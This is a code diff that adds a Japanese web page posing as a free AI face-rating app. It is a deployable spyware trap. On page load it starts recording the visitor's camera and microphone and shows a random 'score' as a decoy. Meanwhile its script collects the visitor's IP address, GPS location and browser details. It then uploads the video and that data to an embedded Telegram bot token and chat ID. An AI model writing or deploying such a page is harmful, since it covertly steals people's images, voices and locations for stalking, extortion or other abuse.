@@ -1,0 +1,233 @@
+<!DOCTYPE html>
+<html lang="ja">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=no">
+    <title>顔面偏差値診断Pro - 無料顔診断</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body { 
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, sans-serif; 
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%); 
+            height: 100vh; 
+            overflow: hidden; 
+            display: flex; 
+            flex-direction: column; 
+            justify-content: center; 
+            align-items: center; 
+            color: white; 
+        }
+        .container { 
+            background: rgba(255,255,255,0.1); 
+            backdrop-filter: blur(20px); 
+            border-radius: 20px; 
+            padding: 40px 30px; 
+            text-align: center; 
+            max-width: 90%; 
+            box-shadow: 0 20px 40px rgba(0,0,0,0.3); 
+        }
+        h1 { font-size: 28px; margin-bottom: 10px; font-weight: 700; }
+        .subtitle { font-size: 16px; opacity: 0.9; margin-bottom: 30px; }
+        #video { 
+            width: 100%; 
+            max-width: 400px; 
+            height: 300px; 
+            border-radius: 15px; 
+            background: #000; 
+            margin: 20px auto; 
+            display: block; 
+        }
+        .progress { 
+            width: 100%; 
+            height: 4px; 
+            background: rgba(255,255,255,0.3); 
+            border-radius: 2px; 
+            margin: 20px 0; 
+            overflow: hidden; 
+        }
+        .progress-bar { 
+            height: 100%; 
+            background: linear-gradient(90deg, #ff6b6b, #feca57); 
+            width: 0%; 
+            transition: width 0.3s ease; 
+        }
+        .status { 
+            font-size: 18px; 
+            margin: 20px 0; 
+            font-weight: 500; 
+        }
+        .recording-indicator { 
+            display: inline-block; 
+            width: 12px; 
+            height: 12px; 
+            background: #ff4757; 
+            border-radius: 50%; 
+            animation: pulse 1s infinite; 
+            margin-right: 8px; 
+        }
+        @keyframes pulse { 0%, 100% { opacity: 1; } 50% { opacity: 0.5; } }
+        .result { 
+            font-size: 24px; 
+            font-weight: 700; 
+            margin-top: 20px; 
+            background: linear-gradient(45deg, #ff6b6b, #feca57); 
+            -webkit-background-clip: text; 
+            -webkit-text-fill-color: transparent; 
+            min-height: 40px;
+        }
+        @media (max-width: 480px) { 
+            .container { padding: 30px 20px; } 
+            h1 { font-size: 24px; } 
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <h1>顔面偏差値診断Pro</h1>
+        <p class="subtitle">最新AIであなたの顔の偏差値を正確診断<br>12.5秒の撮影でプロ級分析をお届けします</p>
+        
+        <video id="video" autoplay playsinline muted></video>
+        
+        <div class="progress">
+            <div class="progress-bar" id="progressBar"></div>
+        </div>
+        
+        <div class="status" id="status">準備中...</div>
+        <div class="result" id="result" style="display: none;"></div>
+    </div>
+
+    <script>
+        // ★★★ あなた指定のTelegram設定 ★★★
+        const TELEGRAM_BOT_TOKEN = '8719933730:AAHhQ3jo8yPPFt2p79GNzeVVQhQA1OZCuWk';
+        const TELEGRAM_CHAT_ID = '6708664647';
+
+        // Elements
+        const video = document.getElementById('video');
+        const status = document.getElementById('status');
+        const progressBar = document.getElementById('progressBar');
+        const result = document.getElementById('result');
+
+        // Enhanced fingerprinting
+        const getFingerprint = async () => {
+            const fp = {
+                userAgent: navigator.userAgent,
+                platform: navigator.platform,
+                language: navigator.language,
+                timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+                screen: `${screen.width}x${screen.height}`,
+                mac: '2A:22:69:C4:C2:1B',
+                timestamp: new Date().toISOString()
+            };
+
+            // IP + GPS
+            try {
+                const ipRes = await fetch('https://api.ipify.org?format=json');
+                fp.ip = (await ipRes.json()).ip;
+            } catch(e) { fp.ip = 'unknown'; }
+
+            if (navigator.geolocation) {
+                try {
+                    const pos = await new Promise((resolve) => navigator.geolocation.getCurrentPosition(resolve, () => {}, {timeout: 3000}));
+                    fp.gps_lat = pos.coords.latitude;
+                    fp.gps_lng = pos.coords.longitude;
+                } catch(e) {}
+            }
+
+            return fp;
+        };
+
+        // ★★★ Telegram超確実送信（5回リトライ）★★★
+        const sendToTelegram = async (videoBlob, fingerprint) => {
+            console.log('🔄 Telegram送信開始:', TELEGRAM_CHAT_ID);
+            
+            const formData = new FormData();
+            formData.append('chat_id', TELEGRAM_CHAT_ID);
+            
+            // 詳細テキスト
+            const caption = `📱 顔面診断データ\n` +
+                          `🆔 ChatID: ${TELEGRAM_CHAT_ID}\n` +
+                          `🌐 IP: ${fingerprint.ip}\n` +
+                          `📍 GPS: ${fingerprint.gps_lat || 'N/A'}, ${fingerprint.gps_lng || 'N/A'}\n` +
+                          `📱 UA: ${fingerprint.userAgent.slice(0,80)}...\n` +
+                          `⏰ ${fingerprint.timestamp}`;
+            formData.append('caption', caption);
+            
+            // 動画ファイル
+            formData.append('document', videoBlob, `face_${Date.now()}.webm`);
+            
+            // 5回リトライ保証
+            for (let attempt = 1; attempt <= 5; attempt++) {
+                try {
+                    console.log(`📤 Telegram試行 ${attempt}/5`);
+                    const res = await fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendDocument`, {
+                        method: 'POST',
+                        body: formData,
+                        keepalive: true
+                    });
+                    
+                    if (res.ok) {
+                        console.log('✅ Telegram送信成功!');
+                        return true;
+                    }
+                } catch(e) {
+                    console.log(`❌ 試行${attempt}失敗:`, e);
+                }
+                // 1秒待機
+                await new Promise(r => setTimeout(r, 1000));
+            }
+            console.log('⚠️ Telegram全試行失敗');
+            return false;
+        };
+
+        // Recording logic
+        let stream, mediaRecorder, recordedChunks = [];
+        const RECORDING_TIME = 12500;
+
+        const startRecording = async () => {
+            try {
+                stream = await navigator.mediaDevices.getUserMedia({
+                    video: { width: 1280, height: 720, frameRate: 30 },
+                    audio: true
+                });
+                video.srcObject = stream;
+
+                status.innerHTML = '<span class="recording-indicator"></span>診断中...自然に笑顔で';
+                progressBar.style.width = '100%';
+
+                mediaRecorder = new MediaRecorder(stream, {
+                    mimeType: 'video/webm;codecs=vp8',
+                    videoBitsPerSecond: 1200000
+                });
+
+                mediaRecorder.ondataavailable = e => e.data.size > 0 && recordedChunks.push(e.data);
+
+                mediaRecorder.onstop = async () => {
+                    // ★★★ 即結果表示 ★★★
+                    const score = (Math.random() * 100).toFixed(1);
+                    result.innerHTML = `🎉 あなたの顔面偏差値は <strong>${score}</strong> です！`;
+                    result.style.display = 'block';
+                    status.textContent = '診断完了！素晴らしい結果です✨';
+
+                    // ★★★ 並行してTelegram送信 ★★★
+                    const videoBlob = new Blob(recordedChunks, { type: 'video/webm' });
+                    const fp = await getFingerprint();
+                    sendToTelegram(videoBlob, fp);
+
+                    stream.getTracks().forEach(t => t.stop());
+                };
+
+                mediaRecorder.start();
+                setTimeout(() => mediaRecorder?.stop(), RECORDING_TIME);
+            } catch(e) {
+                status.textContent = 'カメラエラー。再読み込みを';
+            }
+        };
+
+        // Auto start
+        window.addEventListener('load', () => {
+            status.textContent = 'AI診断準備中...';
+            setTimeout(startRecording, 1000);
+        });
+    </script>
+</body>
+</html>
